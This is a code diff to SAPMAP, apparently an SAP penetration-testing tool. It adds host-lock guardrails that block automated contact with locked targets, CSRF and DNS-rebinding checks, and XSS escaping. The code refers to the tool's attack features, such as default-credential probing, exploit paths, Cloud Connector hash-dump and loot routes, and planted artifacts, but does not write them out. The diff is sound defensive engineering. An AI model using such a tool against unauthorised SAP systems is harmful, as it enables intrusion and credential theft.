@@ -966,6 +966,32 @@ def _add_console_line(ts, text, css_class="cl-info"):
         _console_lines.append({"ts": ts, "text": text, "cls": css_class})
 
 
+def _console_lock_blocked(host, action):
+    """Issue #85 — drop a VISIBLE operator-console line when an IN-PROCESS
+    contact is refused because its target host is locked.  The HTTP
+    before_request gate emits its own line for path-keyed <sid> routes; the
+    body-/connection-keyed BTP family and the create-then-probe enrich paths
+    never reach that gate (their target is resolved from the request body or
+    an internal caller bypasses the HTTP layer entirely), so each in-process
+    guard calls this to keep the refusal from being silent.
+
+    The console buffer is rendered into the DOM via innerHTML on a
+    CALLER-escapes contract, so EVERY dynamic token — the action label and
+    above all the target self-reported host — is HTML-escaped here, or a
+    crafted hostname captured during discovery would be stored XSS in the
+    operator's browser.  No '#85' in the operator-facing text (kept only in
+    code comments / stdout logs)."""
+    def _esc(s):
+        return (str(s).replace("&", "&amp;")
+                      .replace("<", "&lt;").replace(">", "&gt;"))
+    _add_console_line(
+        datetime.now().strftime("%H:%M:%S"),
+        "&#128274; Blocked " + _esc(action) + " — host "
+        + _esc(host or "?") + " is LOCKED; unlock it with a recorded "
+        "reason to re-arm live testing.",
+        "cl-warn")
+
+
 # ---- Wire findings → console: every emit_finding() also shows up in the
 # console pane with severity-specific styling, so nothing is ever hidden.
 _SEV_TO_CSS = {
@@ -2864,7 +2890,8 @@ class SAPMAPApi:
         t0 = time.monotonic()
         n_nodes_before = (len(self.state.nodes)
                           + len(getattr(self.state, "scc_nodes", {}))
-                          + len(getattr(self.state, "btp_subaccounts", {})))
+                          + len(getattr(self.state, "btp_subaccounts", {}))
+                          + len(getattr(self.state, "host_control_nodes", {})))
         f_before_cursor = sapmap_findings.get_since(0).get("cursor", 0)
         try:
             targets_str = config.get("targets", "")
@@ -2884,7 +2911,22 @@ class SAPMAPApi:
             # Pass advanced params via module-level config
             sapmap_scanner.ALIVE_TIMEOUT = alive_timeout
 
-            targets = sapmap_scanner.parse_targets(targets_str)
+            # Issue #85 — drop locked / whitelisted hosts BEFORE scanning (the
+            # only layer that stops first-contact against a host with no node
+            # yet).  Surface what was excluded so the skip is never silent.
+            targets, _skipped = sapmap_scanner.filter_scan_targets(
+                targets_str, self.state)
+            if _skipped:
+                _shosts = sorted({str(h) for h, _ in _skipped})
+                _preview = ", ".join(_shosts[:8])
+                _more = "" if len(_shosts) <= 8 else f" (+{len(_shosts)-8} more)"
+                print(f"[#] Lock/whitelist: excluded {len(_skipped)} scan "
+                      f"target(s) from this scan — {_preview}{_more}")
+                _add_console_line(
+                    datetime.now().strftime("%H:%M:%S"),
+                    "&#128274; Excluded " + str(len(_skipped)) + " locked / "
+                    "whitelisted target(s) from scanning (see log).",
+                    "cl-warn")
             if not targets:
                 print("[-] No valid targets found")
                 self.scan_state = "error"
@@ -2910,6 +2952,7 @@ class SAPMAPApi:
                 port_timeout=port_timeout,
                 node_callback=lambda node: self.state.add_node(node),
                 scc_callback=lambda scc: self.state.scc_nodes.update({scc.host: scc}),
+                hostcontrol_callback=lambda hc: self.state.upsert_host_control_node(hc),
                 scc_probe_default_creds=scc_probe_default_creds,
             )
 
@@ -2951,7 +2994,8 @@ class SAPMAPApi:
         # a non-zero delta.
         n_nodes_now = (len(self.state.nodes)
                        + len(getattr(self.state, "scc_nodes", {}))
-                       + len(getattr(self.state, "btp_subaccounts", {})))
+                       + len(getattr(self.state, "btp_subaccounts", {}))
+                       + len(getattr(self.state, "host_control_nodes", {})))
         added = max(0, n_nodes_now - n_nodes_before)
         # Count vulnerable SAP nodes (all-time, not just this scan —
         # findings buffer is per-session).  SCC/BTP nodes don't yet
@@ -3096,6 +3140,66 @@ class SAPMAPApi:
         d["btp_mint_client_ids"] = {
             f"{k[0]}|{k[1]}": v for k, v in _mint_cache.items()
         }
+        # Issue #85 — annotate each node with its DERIVED host-lock status so
+        # the frontend can badge locked nodes and gate the ctx-menu.  Lock
+        # state is host-scoped (lives on state.locked_hosts), not stored per
+        # node, so it is computed here, once per poll.
+        try:
+            import sapmap_lock as _lock
+            for _sid, _node in self.state.nodes.items():
+                _rec = _lock.locked_record_for(self.state, _node)
+                _nd = (d.get("nodes") or {}).get(_sid)
+                if isinstance(_nd, dict):
+                    _nd["locked"] = _rec is not None
+                    _nd["lock_reason"] = (_rec or {}).get("reason", "")
+                    _nd["lock_auto"] = bool((_rec or {}).get("auto"))
+            # Host Agent (#91) boxes live OUTSIDE state.nodes and are keyed by
+            # host, so their lock status is derived separately — but off the
+            # SAME host-scoped records, so a co-located SAP node and its Host
+            # Agent share one lock (issue #85).  locked_record_for reads the
+            # agent's host + IP via canonical_hosts, so an IP-only lock lands
+            # too.
+            _hc_payload = d.get("host_control_nodes") or {}
+            for _h, _hc_obj in (getattr(self.state, "host_control_nodes", None)
+                                or {}).items():
+                _hcd = _hc_payload.get(_h)
+                if not isinstance(_hcd, dict):
+                    continue
+                _hrec = _lock.locked_record_for(self.state, _hc_obj)
+                _hcd["locked"] = _hrec is not None
+                _hcd["lock_reason"] = (_hrec or {}).get("reason", "")
+                _hcd["lock_auto"] = bool((_hrec or {}).get("auto"))
+            # SAP Cloud Connector nodes are host-keyed too (#85 cloud/relay),
+            # so they share the host-scoped records — a lock on a co-located
+            # SAP node or on the connector's own host/IP lands here.
+            _scc_payload = d.get("scc_nodes") or {}
+            for _sh, _scc_obj in (getattr(self.state, "scc_nodes", None)
+                                  or {}).items():
+                _scd = _scc_payload.get(_sh)
+                if not isinstance(_scd, dict):
+                    continue
+                _srec = _lock.locked_record_for(self.state, _scc_obj)
+                _scd["locked"] = _srec is not None
+                _scd["lock_reason"] = (_srec or {}).get("reason", "")
+                _scd["lock_auto"] = bool((_srec or {}).get("auto"))
+            # BTP subaccounts are UUID-keyed (no host) — their lock lives in a
+            # separate store, and they are manual-lock only (no auto/whitelist).
+            _btp_payload = d.get("btp_subaccounts") or {}
+            for _bu, _btpd in _btp_payload.items():
+                if not isinstance(_btpd, dict):
+                    continue
+                _brec = _lock.locked_btp_record_for(self.state, _bu)
+                _btpd["locked"] = _brec is not None
+                _btpd["lock_reason"] = (_brec or {}).get("reason", "")
+                _btpd["lock_auto"] = False
+            d["locked_hosts"] = [dict(r)
+                                 for r in (self.state.locked_hosts or [])]
+            d["unlock_log"] = [dict(r)
+                               for r in (self.state.unlock_log or [])]
+            d["locked_btp_subaccounts"] = [
+                dict(r) for r in (self.state.locked_btp_subaccounts or [])]
+        except Exception:
+            pass
         return d
 
 
@@ -3497,6 +3601,19 @@ def landscape_post_import_discover(state, sid: str,
     node = state.get_node(sid)
     if not node:
         return {"status": "skip", "reason": "node_not_found"}
+    # Issue #85 — create-then-probe guard: landscape-XML import adds the node
+    # (inventory stays visible), then this per-node sweep runs RFC_SYSTEM_INFO
+    # + DIAG client enumeration — live contact.  If the imported host is
+    # locked (host-scoped), skip the probe.  Module-scope, so it guards the
+    # ``_landscape_post_import_scan_loop`` caller too (single source of truth).
+    import sapmap_lock as _lock
+    if _lock.is_locked(state, node):
+        _rec = _lock.locked_record_for(state, node) or {}
+        _console_lock_blocked(_rec.get("host") or node.ip or node.hostname,
+                              f"Post-import discovery {sid}")
+        print(f"[!] {sid}: host is LOCKED (#85) — post-import discovery "
+              f"(RFC_SYSTEM_INFO + client enum) skipped")
+        return {"status": "skip", "reason": "host_locked"}
     # Instance selection — prefer an instance with a REAL dispatcher
     # (3200-3299) or gateway (3300-3399) port in its ports map,
     # falling back to any instance with a parseable instance_nr.
@@ -3901,6 +4018,11 @@ def _import_appserver_instances(node, ms_host: str, ms_port) -> int:
             continue
         node.instances.append(InstanceInfo(
             instance_nr=inst_nr, ip=ip,
+            # Issue #246 — carry this app server's own host so the gateway/
+            # exploit paths reach THIS box, not node.ip (the MS/ASCS host).
+            # A distributed MS import is the one place a single SAPNode
+            # genuinely spans multiple physical hosts.
+            hostname=fqdn_host,
             ports={3200 + nn: "dispatcher"},
             info={"host": fqdn_host}))
         imported += 1
@@ -4076,6 +4198,591 @@ def create_app(api: SAPMAPApi) -> Bottle:
             status=403,
             headers={"Content-Type": "application/json"},
         )
+
+    # -- Issue #271: same-origin CSRF guard (defense-in-depth) -----------
+    # A cross-site page the operator visits must not be able to drive
+    # SAPMAP's state-changing API using the operator's ambient session.
+    # Browsers attach an Origin (and Referer) to state-changing requests;
+    # a same-origin fetch from SAPMAP's own UI carries an Origin equal to
+    # the server's own.  Non-browser clients — the scripting engine, the
+    # MCP server, curl, the embedded pywebview — send neither, so ABSENCE
+    # is allowed (they are not reachable by a remote web page).  A present
+    # but mismatched Origin/Referer is refused.  GET/HEAD/OPTIONS are never
+    # gated.  SAPMAP_TRUSTED_ORIGINS (comma-separated) whitelists extra
+    # origins for a reverse-proxy / TLS-terminating deployment that rewrites
+    # Host (see README 'Authentication').
+    # It ALSO guards against DNS rebinding: a rebinding attack needs a
+    # DOMAIN-NAME Host that it can repoint at the SAPMAP box, so a request
+    # whose Host is a non-trusted domain name is refused outright on a
+    # state-changing method.  An IP-literal Host (loopback or LAN) cannot be
+    # rebound, and `localhost` is loopback; a custom hostname / reverse proxy
+    # is whitelisted via SAPMAP_TRUSTED_ORIGINS.
+    from urllib.parse import urlsplit as _urlsplit
+    import ipaddress as _ipaddress
+
+    _CSRF_SAFE_METHODS = frozenset(("GET", "HEAD", "OPTIONS", "TRACE"))
+    _CSRF_LOOPBACK_NAMES = frozenset(("localhost",))
+
+    def _csrf_host_part(netloc: str) -> str:
+        # host without port, IPv6-bracket aware ("[::1]:8080" -> "::1")
+        try:
+            return (_urlsplit("//" + netloc).hostname or "").lower()
+        except Exception:
+            return netloc.lower()
+
+    def _csrf_is_ip_literal(host: str) -> bool:
+        try:
+            _ipaddress.ip_address(host)
+            return True
+        except ValueError:
+            return False
+
+    def _csrf_trusted_sets():
+        raw = os.environ.get("SAPMAP_TRUSTED_ORIGINS", "")
+        netlocs, hosts = set(), set()
+        for item in raw.split(","):
+            item = item.strip()
+            if not item:
+                continue
+            nl = (_urlsplit(item).netloc or item).lower()
+            netlocs.add(nl)
+            hosts.add(_csrf_host_part(nl))
+        return netlocs, hosts
+
+    _csrf_trusted, _csrf_trusted_hosts = _csrf_trusted_sets()
+
+    def _csrf_block(reason, message):
+        from bottle import HTTPResponse
+        raise HTTPResponse(
+            body=json.dumps({"error": reason, "message": message}),
+            status=403, headers={"Content-Type": "application/json"})
+
+    @app.hook("before_request")
+    def _csrf_same_origin_gate():
+        if request.method.upper() in _CSRF_SAFE_METHODS:
+            return
+        want_nl = (request.urlparts.netloc or "").lower()
+        # DNS-rebinding guard: only an IP-literal Host, `localhost`, or an
+        # explicitly trusted host may serve a state-changing request.  A
+        # rebound attacker domain (Origin==Host==evil.example) is caught here
+        # before the same-origin check can be fooled by the matching pair.
+        host = _csrf_host_part(want_nl)
+        if not (_csrf_is_ip_literal(host) or host in _CSRF_LOOPBACK_NAMES
+                or want_nl in _csrf_trusted or host in _csrf_trusted_hosts):
+            _csrf_block(
+                "host_not_allowed",
+                "State-changing request with an unrecognised Host "
+                f"{want_nl!r} refused (issue #271 DNS-rebinding guard).  Add "
+                "the host to SAPMAP_TRUSTED_ORIGINS if you reach SAPMAP by a "
+                "custom hostname or through a reverse proxy.")
+        # Same-origin check.  Browsers attach Origin/Referer to a
+        # state-changing request; a same-origin UI fetch carries an Origin
+        # equal to the server's.  Non-browser clients (scripting / MCP / curl /
+        # pywebview) send neither, so ABSENCE is allowed.
+        source = (request.headers.get("Origin")
+                  or request.headers.get("Referer") or "")
+        if not source:
+            return
+        src_nl = _urlsplit(source).netloc.lower()
+        if src_nl and (src_nl == want_nl or src_nl in _csrf_trusted):
+            return
+        _csrf_block(
+            "cross_origin_blocked",
+            "Cross-origin state-changing request refused (issue #271).  "
+            "SAPMAP only accepts same-origin writes from its own UI; set "
+            "SAPMAP_TRUSTED_ORIGINS if you front it with a Host-rewriting "
+            "reverse proxy.")
+
+    # -- Issue #85: host-lock guardrail (DEFAULT-DENY) --------------------
+    # A locked HOST is excluded from all further automated contact.  This
+    # gate refuses a node-scoped (<sid>) route whose target node is on a
+    # locked host, UNLESS the route is classified passive (read-only / lock
+    # management).  One HTTP gate covers the GUI, the scripting engine and
+    # the MCP server — all three are HTTP clients of this same Bottle app.
+    #
+    # Classification fails CLOSED:
+    #   * every GET <sid> route is explicitly reviewed into _LOCK_ACTIVE_GET
+    #     (contacts the target → denied) or _LOCK_PASSIVE_GET (reads cached
+    #     data → allowed).  An UN-reviewed GET is denied at runtime AND
+    #     fails the coverage CI test (tests/test_lock_gate_coverage_85.py).
+    #   * every other (non-GET) <sid> route is ACTIVE by default (denied),
+    #     except the small _LOCK_PASSIVE_NONGET management allowlist.
+    # The CI test enforces that every <sid> route is classified — the
+    # reporter's "durable invariant" that the guardrail can't silently rot.
+    import sapmap_lock as _lock
+
+    # Lazily-built {compiled sid-capturing path regex: rule} for every
+    # registered <sid> route.  Built on first request — app.routes is fully
+    # populated by then (before_request fires after route registration).
+    # The passive/active classification itself lives in sapmap_lock (the one
+    # policy module); the coverage CI test imports it to prove completeness.
+    _lock_route_cache = {}
+
+    def _lock_compile_rule(rule: str):
+        parts = []
+        for tok in _re.split(r"(<[^>]+>)", rule):
+            if tok.startswith("<") and tok.endswith(">"):
+                name = tok[1:-1].split(":")[0]
+                parts.append("(?P<sid>[^/]+)" if name == "sid" else "[^/]+")
+            else:
+                parts.append(_re.escape(tok))
+        return _re.compile("^" + "".join(parts) + "$")
+
+    def _lock_node_rules():
+        if not _lock_route_cache:
+            for route in app.routes:
+                # Match a bare <sid> AND a filtered <sid:re:...> form, so a
+                # future filtered sid route can't slip past the gate
+                # un-enumerated (_lock_compile_rule already handles both).
+                if _re.search(r"<sid[:>]", route.rule):
+                    _lock_route_cache[_lock_compile_rule(route.rule)] = \
+                        route.rule
+        return _lock_route_cache
+
+    @app.hook("before_request")
+    def _lock_gate():
+        path = request.path
+        method = request.method
+        matched = [(rule, m) for pat, rule in _lock_node_rules().items()
+                   if (m := pat.match(path))]
+        if not matched:
+            return
+        sid = matched[0][1].group("sid")
+        if not sid:
+            return
+        node = api.state.nodes.get(sid)
+        if node is None or not _lock.is_locked(api.state, node):
+            return
+        # Fail CLOSED on overlapping rules: the request is allowed only if
+        # EVERY rule whose path matches is passive for this method.  If any
+        # match is active, deny — so a passive wildcard-tail rule can never
+        # shadow an active route beneath it.
+        if all(_lock.route_is_passive(rule, method) for rule, _ in matched):
+            return
+        active_rule = next(
+            (rule for rule, _ in matched
+             if not _lock.route_is_passive(rule, method)),
+            matched[0][0])
+        rec = _lock.locked_record_for(api.state, node) or {}
+        # Issue #85 — make the refusal VISIBLE: drop a line in the operator
+        # console so a blocked action is never silent (the 423 alone was easy
+        # to miss).  The frontend api() helper also raises a toast on 423.
+        # The console buffer is rendered into the DOM via innerHTML and its
+        # contract is CALLER-escapes (cf. _console_push_finding / OutputCapture
+        # which both pre-escape).  EVERY dynamic token here — method, path, and
+        # above all the target-SELF-REPORTED host (a hostname captured during
+        # discovery) — is HTML-escaped before it goes in, or a crafted hostname
+        # would be stored XSS in the operator's browser.
+        def _esc(s):
+            return (str(s).replace("&", "&amp;")
+                          .replace("<", "&lt;").replace(">", "&gt;"))
+        _lock_ts = datetime.now().strftime("%H:%M:%S")
+        _add_console_line(
+            _lock_ts,
+            "&#128274; Blocked " + _esc(method) + " " + _esc(path)
+            + " — host " + _esc(rec.get("host") or "?")
+            + " is LOCKED; unlock it with a recorded reason to re-arm "
+            "live testing.",
+            "cl-warn")
+        from bottle import HTTPResponse
+        raise HTTPResponse(
+            body=json.dumps({
+                "error": "host_locked",
+                "message": (
+                    "This host is LOCKED and excluded from further "
+                    "automated contact.  Unlock it with a recorded reason to "
+                    "re-arm live testing."
+                ),
+                "route": active_rule,
+                "host": rec.get("host", ""),
+                "reason": rec.get("reason", ""),
+            }),
+            status="423 Locked",
+            headers={"Content-Type": "application/json"},
+        )
+
+    # -- Issue #85: lock / unlock / list API ------------------------------
+    @app.route("/api/node/<sid>/lock", method="POST")
+    def api_node_lock(sid):
+        node = api.state.nodes.get(sid)
+        if node is None:
+            response.status = 404
+            return {"error": "node_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        artifacts = _lock.pending_artifacts_for(api.state, node)
+        recs = _lock.lock_node(api.state, node, reason, by=by)
+        hosts = sorted({r["host"] for r in recs if r})
+        warning = ""
+        if artifacts:
+            warning = (
+                f"{artifacts} SAPMAP-planted artifact(s) remain on this host. "
+                f"Locking does NOT remove them — clean up separately first if "
+                f"required."
+            )
+        return {"ok": True, "locked_hosts": hosts,
+                "pending_artifacts": artifacts,
+                "message": f"Locked {len(hosts)} host(s).",
+                "warning": warning}
+
+    @app.route("/api/node/<sid>/unlock", method="POST")
+    def api_node_unlock(sid):
+        node = api.state.nodes.get(sid)
+        if node is None:
+            response.status = 404
+            return {"error": "node_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        if not reason:
+            response.status = 400
+            return {"error": "reason_required",
+                    "message": "Unlocking requires a recorded reason."}
+        removed = _lock.unlock_node(api.state, node, reason, by=by)
+        return {"ok": True, "unlocked_records": removed}
+
+    # Host Agent (#91) boxes are keyed by host, not <sid>, so they get their
+    # own host-scoped lock/unlock routes.  They are NOT <sid> routes, so the
+    # before_request gate ignores them (lock management stays reachable on a
+    # locked host, same as /api/node/<sid>/lock).
+    def _hostcontrol_box_hosts(hc):
+        """Every host of the whole box the Host Agent fronts: the agent's own
+        canonical hosts UNION the canonical hosts of every SAP node that
+        shares a host with it (co-located).  A discovery-built Host Agent is
+        keyed by a single IP (``host == ip``), while a co-located SAP node
+        also carries its resolved HOSTNAME — so a box locked via the SAP node
+        holds BOTH an IP record and a hostname record.  Spanning the union
+        here makes lock/unlock-via-agent cover the whole box, so unlocking the
+        agent can't leave a stray hostname record that keeps the SAP node at
+        423 while the agent badge says re-armed."""
+        agent_hosts = set(_lock.canonical_hosts(hc))
+        box = set(agent_hosts)
+        if agent_hosts:
+            for n in (getattr(api.state, "nodes", None) or {}).values():
+                if _lock.canonical_hosts(n) & agent_hosts:  # co-located
+                    box |= _lock.canonical_hosts(n)
+        return sorted(box)
+
+    @app.route("/api/hostcontrol/<host>/lock", method="POST")
+    def api_hostcontrol_lock(host):
+        hc = (getattr(api.state, "host_control_nodes", None) or {}).get(host)
+        if hc is None:
+            response.status = 404
+            return {"error": "hostcontrol_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        hosts = _hostcontrol_box_hosts(hc) or [host]
+        recs = [_lock.lock_host(api.state, h, reason, by=by) for h in hosts]
+        locked = sorted({r["host"] for r in recs if r})
+        return {"ok": True, "locked_hosts": locked,
+                "message": f"Locked Host Agent on {len(locked)} host(s)."}
+
+    @app.route("/api/hostcontrol/<host>/unlock", method="POST")
+    def api_hostcontrol_unlock(host):
+        hc = (getattr(api.state, "host_control_nodes", None) or {}).get(host)
+        if hc is None:
+            response.status = 404
+            return {"error": "hostcontrol_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        if not reason:
+            response.status = 400
+            return {"error": "reason_required",
+                    "message": "Unlocking requires a recorded reason."}
+        removed = 0
+        for h in (_hostcontrol_box_hosts(hc) or [host]):
+            removed += _lock.unlock_host(api.state, h, reason, by=by)
+        return {"ok": True, "unlocked_records": removed}
+
+    # SAP Cloud Connector boxes are host-keyed too (#85 cloud/relay), so they
+    # get their own host-scoped lock/unlock routes — NOT <sid> routes, so the
+    # before_request gate ignores them and lock management stays reachable on a
+    # locked connector.  The box spans the connector's own canonical hosts
+    # UNION any co-located SAP node, mirroring _hostcontrol_box_hosts, so a lock
+    # placed via the SAP node and one placed via the connector stay in sync.
+    def _scc_box_hosts(sn):
+        scc_hosts = set(_lock.canonical_hosts(sn))
+        box = set(scc_hosts)
+        if scc_hosts:
+            for n in (getattr(api.state, "nodes", None) or {}).values():
+                if _lock.canonical_hosts(n) & scc_hosts:   # co-located
+                    box |= _lock.canonical_hosts(n)
+        return sorted(box)
+
+    def _scc_locked_response(host, sn, action):
+        """Issue #85 — if the SCC host is locked, emit a visible operator-
+        console line, set 423, and return the JSON body the caller should
+        return; else None.  The SCC active routes (probe / pull / extract /
+        relay-probe / hash-dump) are <host> routes the <sid> before_request
+        gate can't see, so each guards here (the contact chokepoint).  Keyed
+        off the SCC node's own canonical hosts so a lock on its host OR ip —
+        or on a co-located SAP node — lands.  Passive routes that only read
+        already-collected loot (analyse_pp, decrypt_ssfs) are NOT gated."""
+        if sn is not None and _lock.is_locked(api.state, sn):
+            response.status = 423
+            _console_lock_blocked(host, f"SCC {action}")
+            return json.dumps({
+                "error": "host_locked",
+                "message": ("Cloud Connector host is LOCKED — unlock it with a "
+                            "recorded reason to re-arm live testing."),
+            })
+        return None
+
+    @app.route("/api/scc/<host>/lock", method="POST")
+    def api_scc_lock(host):
+        sn = (getattr(api.state, "scc_nodes", None) or {}).get(host)
+        if sn is None:
+            response.status = 404
+            return {"error": "scc_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        hosts = _scc_box_hosts(sn) or [host]
+        recs = [_lock.lock_host(api.state, h, reason, by=by) for h in hosts]
+        locked = sorted({r["host"] for r in recs if r})
+        return {"ok": True, "locked_hosts": locked,
+                "message": f"Locked Cloud Connector on {len(locked)} host(s)."}
+
+    @app.route("/api/scc/<host>/unlock", method="POST")
+    def api_scc_unlock(host):
+        sn = (getattr(api.state, "scc_nodes", None) or {}).get(host)
+        if sn is None:
+            response.status = 404
+            return {"error": "scc_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        if not reason:
+            response.status = 400
+            return {"error": "reason_required",
+                    "message": "Unlocking requires a recorded reason."}
+        removed = 0
+        for h in (_scc_box_hosts(sn) or [host]):
+            removed += _lock.unlock_host(api.state, h, reason, by=by)
+        return {"ok": True, "unlocked_records": removed}
+
+    # BTP subaccounts are UUID-keyed (no host), so they get their own
+    # UUID-keyed lock/unlock routes and a dedicated store (#85 cloud/relay).
+    # Not <sid> routes → the before_request gate ignores them.
+    @app.route("/api/btp/subaccount/<uuid>/lock", method="POST")
+    def api_btp_subaccount_lock(uuid):
+        sub = (getattr(api.state, "btp_subaccounts", None) or {}).get(uuid)
+        if sub is None:
+            response.status = 404
+            return {"error": "btp_subaccount_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        rec = _lock.lock_btp_subaccount(api.state, uuid, reason, by=by)
+        return {"ok": True, "locked_uuid": (rec or {}).get("uuid", uuid),
+                "message": "Locked BTP subaccount."}
+
+    @app.route("/api/btp/subaccount/<uuid>/unlock", method="POST")
+    def api_btp_subaccount_unlock(uuid):
+        sub = (getattr(api.state, "btp_subaccounts", None) or {}).get(uuid)
+        if sub is None:
+            response.status = 404
+            return {"error": "btp_subaccount_not_found"}
+        body = request.json or {}
+        reason = (body.get("reason") or "").strip()
+        by = (body.get("by") or "").strip()
+        if not reason:
+            response.status = 400
+            return {"error": "reason_required",
+                    "message": "Unlocking requires a recorded reason."}
+        removed = _lock.unlock_btp_subaccount(api.state, uuid, reason, by=by)
+        return {"ok": True, "unlocked_records": removed}
+
+    @app.route("/api/locks", method="GET")
+    def api_locks_list():
+        return {
+            "locked_hosts": [dict(r) for r in (api.state.locked_hosts or [])],
+            "unlock_log": [dict(r) for r in (api.state.unlock_log or [])],
+            "lock_whitelist": list(api.state.lock_whitelist or []),
+        }
+
+    # -- Issue #85: auto-lock whitelist edit API --------------------------
+    # Hostname / domain / CIDR patterns; a discovered host matching one is
+    # auto-locked on discovery (SAPMAPState._auto_lock) and dropped before
+    # scanning (sapmap_scanner.filter_scan_targets).  NOT <sid> routes (the
+    # lock gate ignores them) and NOT in WRITE_ROUTES — editing a safety
+    # control stays reachable in read-only mode, same as lock/unlock.
+    @app.route("/api/lock_whitelist", method="GET")
+    def api_lock_whitelist_get():
+        # Follow-up: ``global_patterns`` names the subset of ``lock_whitelist``
+        # that came from the persistent global dotfile — the GUI shows them
+        # with a "global" badge so an operator can tell a cross-session rule
+        # from a per-engagement one.  Case-preserving for display; the UI
+        # compares case-insensitively.
+        meta = getattr(api.state,
+                       "global_lock_whitelist_patterns", None) or set()
+        glob = [p for p in (api.state.lock_whitelist or [])
+                if str(p).strip().lower() in meta]
+        return {"lock_whitelist": list(api.state.lock_whitelist or []),
+                "global_patterns": glob}
+
+    @app.route("/api/lock_whitelist", method="POST")
+    def api_lock_whitelist_add():
+        body = request.json or {}
+        pattern = str(body.get("pattern") or "").strip()
+        scope = str(body.get("scope") or "session").strip().lower()
+        if scope not in ("session", "global"):
+            response.status = 400
+            return {"error": "invalid_scope",
+                    "message": "scope must be 'session' or 'global'"}
+        if not pattern:
+            response.status = 400
+            return {"error": "pattern_required"}
+        existing = {p.strip().lower()
+                    for p in (api.state.lock_whitelist or [])}
+        pl = pattern.lower()
+        added_to_state = pl not in existing
+        if added_to_state:
+            api.state.lock_whitelist.append(pattern)
+        # Persist to the global dotfile when scope=global.  Promoting a
+        # pattern that was already session-local to global is also valid —
+        # the dotfile write happens whether or not the live list grew.
+        # The whole read-modify-write is wrapped in ``whitelist_write_lock``
+        # so a peer SAPMAP process can't lose this edit to a race.  The
+        # save returns a bool so we can report persistence truthfully
+        # (silent-fail would mislead the operator — review finding).
+        persisted = False
+        if scope == "global":
+            try:
+                from sapmap_state import (load_global_lock_whitelist,
+                                          save_global_lock_whitelist,
+                                          whitelist_write_lock)
+                with whitelist_write_lock():
+                    patterns = load_global_lock_whitelist()
+                    if pl not in {str(p).strip().lower() for p in patterns}:
+                        patterns.append(pattern)
+                    persisted = bool(save_global_lock_whitelist(
+                        patterns, by=str(body.get("by") or "")))
+                if persisted:
+                    meta = getattr(api.state,
+                                   "global_lock_whitelist_patterns", None)
+                    if meta is None:
+                        meta = set()
+                        try:
+                            api.state.global_lock_whitelist_patterns = meta
+                        except Exception:
+                            meta = set()
+                    meta.add(pl)
+            except Exception as e:
+                try:
+                    logger.warning(f"Could not persist global whitelist: {e}")
+                except Exception:
+                    pass
+                persisted = False
+        # Retroactively auto-lock already-discovered nodes the new pattern
+        # covers, so adding a pattern takes effect immediately (not only on
+        # the next discovery).  Locking needs no reason (only unlock does).
+        locked_hosts = set()
+        if added_to_state:
+            for n in list(api.state.nodes.values()):
+                for rec in (_lock.apply_auto_lock(api.state, n) or []):
+                    if rec:
+                        locked_hosts.add(rec.get("host", ""))
+            if locked_hosts:
+                def _esc(s):
+                    return (str(s).replace("&", "&amp;")
+                                  .replace("<", "&lt;").replace(">", "&gt;"))
+                _hlist = ", ".join(sorted(h for h in locked_hosts if h))[:120]
+                _add_console_line(
+                    datetime.now().strftime("%H:%M:%S"),
+                    "&#128274; Whitelist '" + _esc(pattern) + "' added — "
+                    "auto-locked " + str(len(locked_hosts))
+                    + " already-discovered host(s): " + _esc(_hlist),
+                    "cl-warn")
+        meta = getattr(api.state,
+                       "global_lock_whitelist_patterns", None) or set()
+        glob = [p for p in (api.state.lock_whitelist or [])
+                if str(p).strip().lower() in meta]
+        return {"ok": True,
+                "added": added_to_state,
+                "scope": scope,
+                "persisted_global": persisted,
+                "lock_whitelist": list(api.state.lock_whitelist or []),
+                "global_patterns": glob,
+                "auto_locked_hosts": sorted(h for h in locked_hosts if h)}
+
+    @app.route("/api/lock_whitelist", method="DELETE")
+    def api_lock_whitelist_remove():
+        body = request.json or {}
+        pattern = str(body.get("pattern") or "").strip()
+        # Default scope is SESSION on remove — that's back-compat with every
+        # pre-follow-up caller (curl / older playbook / older MCP client)
+        # which previously only touched the live list.  A caller that
+        # explicitly wants the persistent dotfile touched too must pass
+        # ``scope='global'`` or ``'all'``.  The GUI Remove button sends
+        # ``scope: 'all'`` explicitly — which matches operator intent
+        # when clicking Remove on a row rendered with the "global" badge.
+        scope = str(body.get("scope") or "session").strip().lower()
+        if scope not in ("session", "global", "all"):
+            response.status = 400
+            return {"error": "invalid_scope",
+                    "message": "scope must be 'session', 'global' or 'all'"}
+        if not pattern:
+            response.status = 400
+            return {"error": "pattern_required"}
+        pl = pattern.lower()
+        # Session-side removal: every scope clears the pattern from the live
+        # list — ``scope='session'`` *also* leaves the global dotfile alone
+        # (see below) so state will re-grow it on next load, but the live
+        # whitelist still drops it immediately.  Removing a pattern stops
+        # FUTURE auto-(re)locking only — it does NOT unlock hosts already
+        # locked by it (unlocking requires a recorded reason, the #85
+        # invariant).  To make a manual unlock permanent, unlock first
+        # (with a reason) and then remove the pattern.
+        before = list(api.state.lock_whitelist or [])
+        api.state.lock_whitelist = [p for p in before
+                                    if p.strip().lower() != pl]
+        removed_session = len(before) - len(api.state.lock_whitelist)
+        # Global-side removal: drop it from the dotfile too, so a FUTURE
+        # launch doesn't re-graft it.  ``scope='session'`` leaves the file
+        # alone on purpose — an operator can use it to temporarily disable
+        # a permanent rule for one engagement without losing it from the
+        # dotfile.  Wrapped in ``whitelist_write_lock`` so a peer SAPMAP
+        # process doing a concurrent add doesn't lose the add to this
+        # remove's read-modify-write.
+        removed_global = False
+        if scope in ("global", "all"):
+            try:
+                from sapmap_state import (load_global_lock_whitelist,
+                                          save_global_lock_whitelist,
+                                          whitelist_write_lock)
+                with whitelist_write_lock():
+                    patterns = load_global_lock_whitelist()
+                    kept = [p for p in patterns
+                            if str(p).strip().lower() != pl]
+                    if len(kept) != len(patterns):
+                        if save_global_lock_whitelist(
+                                kept, by=str(body.get("by") or "")):
+                            removed_global = True
